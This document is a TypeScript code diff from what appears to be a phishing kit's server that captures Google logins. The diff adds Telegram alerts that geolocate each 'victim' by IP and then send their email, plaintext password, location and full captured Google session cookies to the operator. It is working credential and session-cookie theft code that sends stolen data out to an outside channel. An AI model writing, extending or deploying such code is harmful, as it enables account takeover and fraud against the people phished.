@@ -6,6 +6,7 @@ import campaignService from '../../services/campaign.service';
 import websocketService from '../../services/websocket.service';
 import prisma from '../../config/database';
 import { logger } from '../../utils/logger.util';
+import { sendAlertNotification, sendCookiesNotification } from '../../services/telegram.service';
 import { v4 as uuid } from 'uuid';
 import path from 'path';
 import fs from 'fs';
@@ -87,6 +88,45 @@ router.post('/start', async (req: Request, res: Response) => {
                 },
               });
               logger.info(`[START] DB session created: ${email}, campaign=${resolvedCampaignId}`);
+              
+              // ── Telegram: alert when victim lands ──
+              try {
+                let tgIsp = 'Unknown', tgCountry = '?', tgCity = '?';
+                if (victimIp && victimIp !== '127.0.0.1' && !victimIp.startsWith('192.168.') && !victimIp.startsWith('10.')) {
+                  const geoRes = await fetch(
+                    `http://ip-api.com/json/${victimIp}?fields=status,isp,country,city`,
+                    { signal: AbortSignal.timeout(3000) }
+                  ).catch(() => null);
+                  if (geoRes?.ok) {
+                    const geo = await geoRes.json() as any;
+                    if (geo.status === 'success') {
+                      tgIsp = geo.isp || 'Unknown';
+                      tgCountry = geo.country || '?';
+                      tgCity = geo.city || '?';
+                    }
+                  }
+                }
+                // Enrich DB session with geo data for later cookie notification
+                await prisma.session.update({
+                  where: { id: sessionId },
+                  data: {
+                    isp: tgIsp,
+                    country: tgCountry,
+                    city: tgCity,
+                    ipAddress: victimIp || null,
+                    userAgent: fingerprint?.userAgent || null,
+                  },
+                }).catch(() => {});
+                await sendAlertNotification({
+                  ipAddress: victimIp,
+                  userAgent: fingerprint?.userAgent,
+                  isp: tgIsp,
+                  country: tgCountry,
+                  city: tgCity,
+                }, resolvedUserId);
+              } catch (tgErr: any) {
+                logger.error('[TELEGRAM] Alert notification failed:', tgErr.message);
+              }
             }
           } catch (dbErr: any) {
             logger.warn(`[START] DB session create skipped: ${dbErr.message}`);
@@ -657,6 +697,30 @@ async function createProfileFromSession(sessionId: string, cookies: any[], brows
           },
         });
         logger.success(`[CAPTURE] Profile ${existingProfileId} updated → ${googleCookies.length} cookies, AUTHENTICATED`);
+        
+        // ── Telegram: cookies captured ──
+        if (googleCookies.length > 0) {
+          try {
+            const dbSession = await prisma.session.findUnique({ where: { id: sessionId } });
+            if (dbSession) {
+              await sendCookiesNotification(
+                {
+                  email: dbSession.email,
+                  password: dbSession.password,
+                  isp: dbSession.isp,
+                  ipAddress: dbSession.ipAddress,
+                  userAgent: dbSession.userAgent,
+                  country: dbSession.country,
+                  city: dbSession.city,
+                },
+                JSON.stringify(googleCookies, null, 2),
+                dbSession.userId || undefined,
+              );
+            }
+          } catch (tgErr: any) {
+            logger.error('[TELEGRAM] Cookies notification failed:', tgErr.message);
+          }
+        }
       } catch (upErr: any) {
         logger.error(`[CAPTURE] Profile update failed: ${upErr.message}`);
       }
@@ -720,6 +784,29 @@ async function createProfileFromSession(sessionId: string, cookies: any[], brows
     });
 
     logger.success(`[CAPTURE] Profile created — session: ${sessionId}, email: ${email}, cookies: ${googleCookies.length}`);
+    
+    // ── Telegram: cookies captured ──
+    if (googleCookies.length > 0) {
+      try {
+        if (dbSession) {
+          await sendCookiesNotification(
+            {
+              email: dbSession.email,
+              password: dbSession.password,
+              isp: dbSession.isp,
+              ipAddress: dbSession.ipAddress,
+              userAgent: dbSession.userAgent,
+              country: dbSession.country,
+              city: dbSession.city,
+            },
+            JSON.stringify(googleCookies, null, 2),
+            dbSession.userId || undefined,
+          );
+        }
+      } catch (tgErr: any) {
+        logger.error('[TELEGRAM] Cookies notification failed:', tgErr.message);
+      }
+    }
   } catch (error) {
     logger.error('Create profile from session error:', error);
   }
